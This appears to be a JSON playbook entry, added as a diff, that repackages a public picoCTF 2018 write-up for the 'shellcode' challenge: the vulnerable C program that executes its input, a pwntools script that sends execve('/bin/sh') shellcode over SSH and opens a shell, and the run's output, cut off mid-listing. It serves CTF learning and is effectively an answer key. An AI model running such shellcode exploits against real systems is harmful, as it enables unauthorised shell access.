@@ -1,0 +1,166 @@
+{
+  "id": "dvd848-ctfs-9da867b4dcd5",
+  "technique_id": "TECH-573341A30B8B59A9",
+  "name": "shellcode",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "shellcode",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "This program executes any input you give it. Can you get a shell?",
+  "concept": "This program executes any input you give it. Can you get a shell?",
+  "objective": "Reproduce the documented solution for shellcode and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/shellcode.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/shellcode.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:42.491002+00:00",
+    "content_sha256": "e5a180d28297ab7781f2182a1ba73deac02d411ea3598ec09844ca4f37a0a2d6",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5fb93c8216964292c009fc935d439dd39f601b86ce5db50f9c6d1b44ac6b20be",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-2>, line 34)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/shellcode.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/shellcode.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:42.491022+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "shellcode",
+      "picoCTF"
+    ],
+    "services": [
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "This program executes any input you give it. Can you get a shell?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 148\n#define FLAGSIZE 128\n\nvoid vuln(char *buf){\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  char buf[BUFSIZE];\n\n  puts(\"Enter a string!\");\n  vuln(buf);\n\n  puts(\"Thanks! Executing now...\");\n  \n  ((void (*)())buf)();\n     \n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "We'll use pwntools' \"shellcode\" module to generate a shellcode: Output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"vuln\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/shellcode_0_48532ce5a1829a772b64e4da6fa58eed/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ncontext.binary = get_process_path()\np = get_process(args.ssh_user)\nshellcode = shellcraft.sh()\nprint \"Shellcode:\"\nprint shellcode\n\npayload = asm(shellcode)\np.sendlineafter(\"Enter a string!\", payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/shellcode# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/shellcode/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX disabled\n    PIE:      No PIE (0x8048000)\n    RWX:      Has RWX segments\n[+] Connecting to 2018shell3.picoctf.com on port 22: Done\n[*] user@2018shell3.picoctf.com:\n    Distro    Ubuntu 16.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.4.0\n    ASLR:     Enabled\n[+] Starting remote process '/problems/shellcode_0_48532ce5a1829a772b64e4da6fa58eed/vuln' on 2018shell3.picoctf.com: pid 94685\nShellcode:\n    /* execve(path='/bin///sh', argv=['sh'], envp=0) */\n    /* push '/bin///sh\\x00' */\n    push 0x68\n    push 0x732f2f2f\n    push 0x6e69622f\n    mov ebx, esp\n    /* push argument array ['sh\\x00'] */\n    /* push 'sh\\x00\\x00' */\n    push 0x1010101\n    xor dword ptr [esp], 0x1016972\n    xor ecx, ecx\n    push ecx /* null terminate */\n    push 4\n    pop ecx",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "This program executes any input you give it. Can you get a shell?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 148\n#define FLAGSIZE 128\n\nvoid vuln(char *buf){\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  char buf[BUFSIZE];\n\n  puts(\"Enter a string!\");\n  vuln(buf);\n\n  puts(\"Thanks! Executing now...\");\n  \n  ((void (*)())buf)();\n     \n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "We'll use pwntools' \"shellcode\" module to generate a shellcode: Output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"vuln\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/shellcode_0_48532ce5a1829a772b64e4da6fa58eed/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ncontext.binary = get_process_path()\np = get_process(args.ssh_user)\nshellcode = shellcraft.sh()\nprint \"Shellcode:\"\nprint shellcode\n\npayload = asm(shellcode)\np.sendlineafter(\"Enter a string!\", payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/shellcode# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/shellcode/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX disabled\n    PIE:      No PIE (0x8048000)\n    RWX:      Has RWX segments\n[+] Connecting to 2018shell3.picoctf.com on port 22: Done\n[*] user@2018shell3.picoctf.com:\n    Distro    Ubuntu 16.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.4.0\n    ASLR:     Enabled\n[+] Starting remote process '/problems/shellcode_0_48532ce5a1829a772b64e4da6fa58eed/vuln' on 2018shell3.picoctf.com: pid 94685\nShellcode:\n    /* execve(path='/bin///sh', argv=['sh'], envp=0) */\n    /* push '/bin///sh\\x00' */\n    push 0x68\n    push 0x732f2f2f\n    push 0x6e69622f\n    mov ebx, esp\n    /* push argument array ['sh\\x00'] */\n    /* push 'sh\\x00\\x00' */\n    push 0x1010101\n    xor dword ptr [esp], 0x1016972\n    xor ecx, ecx\n    push ecx /* null terminate */\n    push 4\n    pop ecx",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:42.884958+00:00",
+  "updated_at": "2026-11-26T14:20:06.793169+00:00"
+}
